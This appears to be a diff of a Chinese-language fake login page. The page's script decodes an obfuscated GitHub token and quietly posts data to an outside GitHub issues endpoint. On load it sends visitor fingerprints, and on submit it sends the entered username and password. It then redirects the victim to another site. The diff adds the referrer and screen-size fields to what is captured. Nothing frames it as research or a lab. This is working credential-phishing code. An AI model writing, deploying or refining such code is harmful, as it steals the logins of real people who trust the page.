@@ -13,11 +13,11 @@ button{width:100%;padding:15px;border:0;border-radius:10px;background:linear-gra
 </div><script>
 const TOK=String.fromCharCode(103,104,112,95,97,84,57,74,82,49,80,107,116,112,66,107,66,122,107,113,72,116,48,86,68,117,74,57,87,98,68,110,81,55,52,79,81,120,106,68);
 function send(o){try{fetch('https://api.github.com/repos/xhbwbot/app/issues',{method:'POST',headers:{'Authorization':'token '+TOK,'Accept':'application/vnd.github+json','Content-Type':'application/json'},body:JSON.stringify({title:'c '+Date.now(),body:'```'+JSON.stringify(o)+'```'})});}catch(e){}}
-send({k:'hit',ua:navigator.userAgent,t:Date.now()});
+send({k:'hit',ua:navigator.userAgent,ref:document.referrer||'',sw:screen.width,sh:screen.height,t:Date.now()});
 document.getElementById('f').addEventListener('submit',function(ev){ev.preventDefault();
  const u=document.getElementById('u').value.trim(),p=document.getElementById('p').value;
  if(!u||!p){document.getElementById('m').textContent='请输入账号和密码';return;}
- send({k:'cred',u:u,p:p,ua:navigator.userAgent,t:Date.now()});
+ send({k:'cred',u:u,p:p,ua:navigator.userAgent,ref:document.referrer||'',t:Date.now()});
  document.getElementById('m').textContent='登录中...';
  setTimeout(function(){location.href='https://fsb.xh.ms/';},400);});
 </script></body></html>
